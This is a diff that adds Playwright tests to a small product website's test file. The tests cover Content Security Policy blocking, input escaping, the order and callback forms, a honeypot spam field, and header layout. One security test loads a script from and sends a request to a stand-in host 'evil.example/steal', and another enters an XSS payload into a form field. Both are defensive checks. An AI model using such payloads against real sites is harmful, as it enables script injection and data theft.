@@ -7,6 +7,7 @@ const KARAKAN_AREAS = [80, 100, 120, 140, 160, 200];
 const NAV_IDS = ['home', 'products', 'electric', 'ten', 'calculator', 'advantages', 'faq', 'contact'];
 // Third-party hosts the page loads from; their network failures are not site bugs.
 const CDN = /fonts\.googleapis|fonts\.gstatic|cdnjs\.cloudflare|unpkg|jsdelivr/;
+const FORM = 'https://formsubmit.co/**';
 
 /** Collect uncaught exceptions and console errors, minus CDN/network noise. */
 function trackErrors(page) {
@@ -165,3 +166,124 @@ for (const width of [360, 390]) {
     });
   }
 }
+
+test.describe('security', () => {
+  test('the page loads nothing from other companies and breaks none of its own rules', async ({ page }) => {
+    const outside = [], problems = [];
+    page.on('request', (r) => { if (!/^(http:\/\/127\.0\.0\.1|data:|blob:)/.test(r.url())) outside.push(r.url()); });
+    page.on('response', (r) => { if (r.status() >= 400 && !r.url().endsWith('favicon.ico')) problems.push(`${r.status()} ${r.url()}`); });
+    page.on('console', (m) => { if (/Content Security Policy/i.test(m.text())) problems.push(m.text()); });
+    await page.goto('/index.html', { waitUntil: 'load' });
+    for (const id of ['electric', 'ten', 'hydrant', 'contact']) { await page.locator(`#${id}`).scrollIntoViewIfNeeded(); await page.waitForTimeout(200); }
+    expect(outside).toEqual([]);
+    expect(problems).toEqual([]);
+    expect(await page.evaluate(() => typeof window.THREE)).toBe('object');
+  });
+
+  test('scripts and requests to unknown addresses are blocked', async ({ page }) => {
+    await open(page);
+    const blocked = await page.evaluate(async () => {
+      const seen = [];
+      document.addEventListener('securitypolicyviolation', (e) => seen.push(e.effectiveDirective));
+      const s = document.createElement('script'); s.src = 'https://evil.example/x.js'; document.body.appendChild(s);
+      await fetch('https://evil.example/steal').catch(() => {});
+      await new Promise((r) => setTimeout(r, 300));
+      return seen;
+    });
+    expect(blocked).toContain('script-src-elem');
+    expect(blocked).toContain('connect-src');
+  });
+
+  test('text typed by a visitor is shown as text, never run as code', async ({ page }) => {
+    await page.route(FORM, (r) => r.fulfill({ json: { success: 'false' } }));
+    await open(page);
+    await page.locator('#contact-name').fill('<img src=x onerror="window.hacked=1">');
+    await page.locator('#contact-phone').fill('99112233');
+    await page.locator('form button[type="submit"]').click();
+    await expect(page.locator('#receipt-details')).toContainText('<img src=x');
+    expect(await page.evaluate(() => window['hacked'])).toBeUndefined();
+  });
+
+  test('every icon on the page is in the icon font', async ({ page }) => {
+    await open(page);
+    const fs = require('fs'), path = require('path');
+    const root = path.join(__dirname, '..');
+    const text = ['index.html', 'js/boiler-3d.js', 'js/hydrant-3d.js'].map((f) => fs.readFileSync(path.join(root, f), 'utf8')).join('');
+    const css = fs.readFileSync(path.join(root, 'fonts/fonts.css'), 'utf8');
+    const missing = [...new Set(text.match(/\bfa-[a-z0-9-]+/g))].filter((n) => !['fa-solid', 'fa-regular'].includes(n) && !css.includes(`.${n}::before`));
+    expect(missing, 'run tools/build-icons.py').toEqual([]);
+  });
+});
+
+test.describe('orders', () => {
+  test('a callback request is sent once, with the right details', async ({ page }) => {
+    const sent = [];
+    await page.route(FORM, (r) => { sent.push(r.request().postDataJSON()); return r.fulfill({ json: { success: 'true' } }); });
+    await open(page);
+    await page.locator('#contact-name').fill('Бат');
+    await page.locator('#contact-phone').fill('+976 9911-2233');
+    await page.locator('form button[type="submit"]').click();
+    await expect(page.locator('#toast-container')).toContainText('амжилттай');
+    expect(sent).toHaveLength(1);
+    expect(sent[0]).toMatchObject({ name: 'Бат', phone: '9911-2233' });
+  });
+
+  test('a cart order is sent with its items and total', async ({ page }) => {
+    const sent = [];
+    await page.route(FORM, (r) => { sent.push(r.request().postDataJSON()); return r.fulfill({ json: { success: 'true' } }); });
+    await open(page);
+    await page.locator('#product-grid button[onclick^="addToCart"]').first().click();
+    await page.locator('button[aria-label="Сагс"]').click();
+    await expect(page.locator('#checkout-submit')).toBeVisible();
+    await page.locator('#checkout-name').fill('Бат');
+    await page.locator('#checkout-phone').fill('99112233');
+    await page.locator('#checkout-submit').click();
+    await expect(page.locator('#receipt-title')).toContainText('Баярлалаа');
+    expect(sent).toHaveLength(1);
+    expect(sent[0].items).toHaveLength(1);
+    expect(sent[0].total).toBeGreaterThan(0);
+    await expect(page.locator('#cart-badge')).toHaveText('0');
+  });
+
+  test('a spam robot that fills the hidden field sends nothing', async ({ page }) => {
+    let sent = 0;
+    await page.route(FORM, (r) => { sent += 1; return r.fulfill({ json: { success: 'true' } }); });
+    await open(page);
+    await expect(page.locator('#contact-website')).toBeHidden();
+    await page.evaluate(() => { document.getElementById('contact-website').value = 'spam'; });
+    await page.locator('#contact-name').fill('Robot');
+    await page.locator('#contact-phone').fill('99112233');
+    await page.locator('form button[type="submit"]').click();
+    await expect(page.locator('#receipt-title')).toContainText('илгээгдээгүй');
+    expect(sent).toBe(0);
+  });
+});
+
+test('the "page not found" page leads home and to the phones', async ({ page }) => {
+  await page.goto('/404.html');
+  await expect(page.locator('a[href="/"]')).toBeVisible();
+  for (const p of PHONES) await expect(page.locator(`a[href="tel:${p}"]`)).toBeVisible();
+});
+
+for (const width of [1280, 1366, 1536]) {
+  for (const big of [false, true]) {
+    test(`company name fits in the header at ${width}px${big ? ' with big text' : ''}`, async ({ page }) => {
+      await page.setViewportSize({ width, height: 800 });
+      if (big) await page.addInitScript(() => localStorage.setItem('ab-big-text', '1'));
+      await open(page);
+      const { name, limit } = await page.evaluate(() => {
+        const next = [document.querySelector('#desktop-nav'), document.querySelector('nav.sticky button')].find((e) => e.getBoundingClientRect().width > 0);
+        return { name: document.querySelector('.brand-name').getBoundingClientRect().right, limit: next.getBoundingClientRect().left };
+      });
+      expect(name).toBeLessThanOrEqual(limit);
+      expect(await page.evaluate(() => document.documentElement.scrollWidth - document.documentElement.clientWidth)).toBeLessThanOrEqual(0);
+    });
+  }
+}
+
+test('an empty cart does not offer a send button', async ({ page }) => {
+  await open(page);
+  await page.locator('button[aria-label="Сагс"]').click();
+  await expect(page.locator('#cart-items-list')).toContainText('хоосон');
+  await expect(page.locator('#checkout-submit')).toBeHidden();
+});
